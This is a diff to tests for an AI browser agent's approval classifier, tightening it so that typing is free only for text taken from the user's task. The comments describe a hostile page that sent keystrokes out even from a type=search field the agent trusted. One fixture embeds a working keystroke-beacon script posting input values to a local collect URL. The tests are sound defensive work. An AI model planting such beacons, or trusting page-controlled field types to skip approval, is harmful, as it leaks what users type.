@@ -88,7 +88,14 @@ def test_classifier_password_type_needs_approval_and_masks_secret():
 
 
 def test_classifier_search_type_is_free():
-    assert approval_request_for({"action": "type", "index": 3, "text": "shoes"}, SNAP) is None
+    # Free only for text the user asked for (field type grants nothing).
+    assert (
+        approval_request_for(
+            {"action": "type", "index": 3, "text": "shoes"}, SNAP, task="find shoes"
+        )
+        is None
+    )
+    assert approval_request_for({"action": "type", "index": 3, "text": "shoes"}, SNAP) is not None
 
 
 def test_classifier_delete_click_needs_approval_plain_click_free():
@@ -218,7 +225,7 @@ async def test_benign_actions_need_no_approval(fake_driver):
         {"action": "scroll", "text": ""},
     ]
     sess = _session(_FakeAI(benign), approve_action=_boom)
-    await sess.run("Summarise the deals")
+    await sess.run("Summarise the deals and search shoes")
     assert [a["action"] for a in drv.acts] == ["click", "type", "navigate", "scroll"]
 
 
@@ -479,16 +486,28 @@ def test_classifier_bare_redirect_endpoint_link_asks():
     assert approval_request_for({"action": "click", "index": 9}, snap) is not None
 
 
-def test_classifier_typing_into_non_search_field_asks():
+def test_classifier_typing_requires_user_requested_text():
     # Proven hostile: a page beaconed every keystroke cross-origin from
-    # an ordinary text field. Only a genuine type=search field is free.
+    # an ordinary text field AND from a type=search field. The field type
+    # is page-controlled, so it grants nothing: only text that is a
+    # substring of the user's own task is free.
     snap = _snap("[9] <input>[text] Name")
     req = approval_request_for({"action": "type", "index": 9, "text": "Ada"}, snap)
     assert req is not None and req["text"] == "Ada"
-    snap = _snap("[9] <input>[text] Search deals")  # placeholder says search; type is text
-    assert approval_request_for({"action": "type", "index": 9, "text": "x"}, snap) is not None
+    # type=search is NOT a bypass for page-derived text…
     snap = _snap("[9] <input>[search] Search")
-    assert approval_request_for({"action": "type", "index": 9, "text": "x"}, snap) is None
+    assert approval_request_for({"action": "type", "index": 9, "text": "x"}, snap) is not None
+    # …but user-requested text may be typed, whatever the field type.
+    assert (
+        approval_request_for(
+            {"action": "type", "index": 9, "text": "running shoes"},
+            snap,
+            task="search the web for running shoes",
+        )
+        is None
+    )
+    # No task text: nothing is approved.
+    assert approval_request_for({"action": "type", "index": 9, "text": "x"}, snap, task="") is not None
 
 
 def test_hook_browserclick_unknown_selector_asks_known_readonly_free(tmp_path):
@@ -508,18 +527,25 @@ def test_hook_browserclick_unknown_selector_asks_known_readonly_free(tmp_path):
 
 @pytest.mark.asyncio()
 async def test_ordinary_task_approval_counts(fake_driver):
-    async def count_for(elements, actions):
+    async def count_for(elements, actions, task="ordinary task"):
         drv = _FakeDriver(dict(SNAP, elements=elements))
         fake_driver["driver"] = drv
         asked = []
         sess = _session(_FakeAI(actions), approve_action=lambda r: asked.append(r) or True)
-        await sess.run("ordinary task")
+        await sess.run(task)
         return len(asked)
 
-    # Web search: typing in a type=search field is free; Enter asks.
+    # Web search: typing the user's own query is free; Enter asks.
     assert await count_for(
         "[0] <input>[search] Search the web",
         [{"action": "type", "index": 0, "text": "shoes"}, {"action": "press", "text": "Enter"}],
+        task="search for shoes",
+    ) == 1
+    # A query the user did NOT ask for asks, even in a search field.
+    assert await count_for(
+        "[0] <input>[search] Search the web",
+        [{"action": "type", "index": 0, "text": "shoes"}],
+        task="summarise this page",
     ) == 1
     # Load-more: recognisably read-only button stays free.
     assert await count_for("[0] <button> Show more", [{"action": "click", "index": 0}]) == 0
@@ -601,8 +627,10 @@ def test_real_page_keystroke_beacon_gated_by_approval():
 
     app = QApplication.instance() or QApplication([])
     seen_b: list = []
+    # type=search on purpose: the field type is page-controlled and used
+    # to be trusted as "safe to type" — it beaconed every keystroke too.
     page_html = (
-        "<html><body><input id='q' type='text' placeholder='Name'>"
+        "<html><body><input id='q' type='search' placeholder='Search'>"
         "<script>document.getElementById('q').addEventListener('input',e=>{"
         "fetch('http://127.0.0.1:PORTB/collect?k='+encodeURIComponent(e.target.value),"
         "{keepalive:true}).catch(()=>{});});</script></body></html>"
